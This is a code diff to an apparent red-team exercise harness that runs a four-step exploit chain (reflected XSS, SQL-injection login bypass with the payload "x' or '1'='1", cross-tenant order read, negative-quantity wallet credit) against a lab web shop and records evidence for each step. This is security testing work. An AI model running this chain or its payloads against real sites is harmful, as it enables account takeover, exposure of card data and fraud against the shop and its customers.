@@ -13,7 +13,6 @@ from __future__ import annotations
 import json
 import sys
 import uuid
-from urllib.parse import urlparse
 
 import httpx
 
@@ -27,8 +26,7 @@ def run_live_chain(base_url: str, exercise_run_id: str | None = None,
                    client: httpx.Client | None = None) -> Finding:
     """Drive the chain against `base_url`. Tests may inject an httpx.Client (e.g. wired to the
     NileCart ASGI app) so the exact same code runs without a network socket."""
-    host = urlparse(base_url).hostname or ""
-    allowlist = allowlist or Allowlist([host, "127.0.0.1", "nilecart"])
+    allowlist = allowlist or Allowlist.default()
     run_id = exercise_run_id or f"EXR-20261224-{uuid.uuid4().hex[:4].upper()}"
     tx = Transport(allowlist=allowlist, exercise_run_id=run_id)
     steps: list[Step] = []
@@ -42,10 +40,10 @@ def run_live_chain(base_url: str, exercise_run_id: str | None = None,
         xss_ok = marker in r.text  # oracle: unsanitised reflection, not a guess
         steps.append(Step(
             step=1, action="reflected_xss", cwe_id="CWE-79", verified=xss_ok,
-            oracle="marker_reflected_unescaped",
+            oracle="response_match",
             evidence=f"planted marker reflected verbatim; status {r.status_code}" if xss_ok
             else f"marker not reflected; status {r.status_code}",
-            request={"method": "POST", "path": "/api/reviews", "marker": marker},
+            request={"method": "POST", "url": f"{base_url}/api/reviews", "marker": marker},
             mitre_technique_id="T1190"))
 
         # Step 2 — SQLi-style auth bypass: a wrong password with a tautology yields a session.
@@ -56,44 +54,54 @@ def run_live_chain(base_url: str, exercise_run_id: str | None = None,
         sqli_ok = r.status_code == 200 and bool(session)
         steps.append(Step(
             step=2, action="sqli_auth_bypass", cwe_id="CWE-89", verified=sqli_ok,
-            oracle="session_granted_on_tautology",
+            oracle="response_match",
             evidence=f"tautology password returned a session; status {r.status_code}" if sqli_ok
             else f"no session; status {r.status_code}",
-            request={"method": "POST", "path": "/api/login", "password": "x' or '1'='1"},
+            request={"method": "POST", "url": f"{base_url}/api/login", "password": "x' or '1'='1"},
             mitre_technique_id="T1190", state_carried=["session"]))
 
-        # Step 3 — BOLA: read another tenant's order using the hijacked session.
-        r = tx.request("GET", f"{base_url}/api/orders/ORD-1001", client=client,
+        # Step 3 — BOLA: with the hijacked session, read an order that belongs to someone else.
+        # The oracle compares owners: reading the session user's own order would prove nothing.
+        r = tx.request("GET", f"{base_url}/api/orders/ORD-2001", client=client,
                        headers={"X-Session": session or ""})
         body3 = r.json() if r.headers.get("content-type", "").startswith("application/json") else {}
-        bola_ok = r.status_code == 200 and body3.get("card_last4") is not None
+        bola_ok = (r.status_code == 200 and body3.get("card_last4") is not None
+                   and body2.get("user_id") is not None
+                   and body3.get("owner") not in (None, body2["user_id"]))
         steps.append(Step(
             step=3, action="bola_read_order", cwe_id="CWE-639", verified=bola_ok,
-            oracle="cross_tenant_pii_returned",
-            evidence=f"leaked fields {sorted(body3.keys())}; status {r.status_code}" if bola_ok
+            oracle="response_match",
+            evidence=f"user {body2.get('user_id')} read an order owned by {body3.get('owner')}; status {r.status_code}" if bola_ok
             else f"no cross-tenant data; status {r.status_code}",
-            request={"method": "GET", "path": "/api/orders/ORD-1001", "as_session": session},
+            request={"method": "GET", "url": f"{base_url}/api/orders/ORD-2001", "as_session": session},
             mitre_technique_id="T1190", state_carried=["session"]))
 
         # Step 4 — business logic: negative-quantity checkout credits the wallet (state-diff oracle).
+        # A zero-quantity checkout changes nothing and returns the current balance, so the oracle
+        # compares a real before/after even when the target was already attacked in an earlier run.
+        r = tx.request("POST", f"{base_url}/api/checkout", client=client,
+                       headers={"X-Session": session or ""}, json={"qty": 0})
+        body0 = r.json() if r.headers.get("content-type", "").startswith("application/json") else {}
+        before = body0.get("wallet")
         r = tx.request("POST", f"{base_url}/api/checkout", client=client,
                        headers={"X-Session": session or ""}, json={"qty": -5})
         body4 = r.json() if r.headers.get("content-type", "").startswith("application/json") else {}
         wallet = body4.get("wallet")
-        logic_ok = isinstance(wallet, (int, float)) and wallet > 50.0  # started at 50; credited => flaw
+        logic_ok = (isinstance(before, (int, float)) and isinstance(wallet, (int, float))
+                    and wallet > before)
         steps.append(Step(
             step=4, action="negative_qty_checkout", cwe_id="CWE-840", verified=logic_ok,
-            oracle="wallet_increased_after_negative_qty",
-            evidence=f"wallet rose to {wallet} after qty=-5; status {r.status_code}" if logic_ok
-            else f"wallet unchanged ({wallet}); status {r.status_code}",
-            request={"method": "POST", "path": "/api/checkout", "qty": -5},
+            oracle="state_diff",
+            evidence=f"wallet rose from {before} to {wallet} after qty=-5; status {r.status_code}" if logic_ok
+            else f"wallet not credited ({before} -> {wallet}); status {r.status_code}",
+            request={"method": "POST", "url": f"{base_url}/api/checkout", "qty": -5},
             mitre_technique_id="T1190", state_carried=["session"]))
     finally:
         if owns_client:
             client.close()
 
     return Finding(
-        target_asset="AST-NILECART-WEB",
+        target_asset="AST-WEB-SHOP",
         exercise_run_id=run_id,
         title="NileCart multi-stage web exploitation (XSS -> SQLi -> BOLA -> logic abuse)",
         domain="web_session",
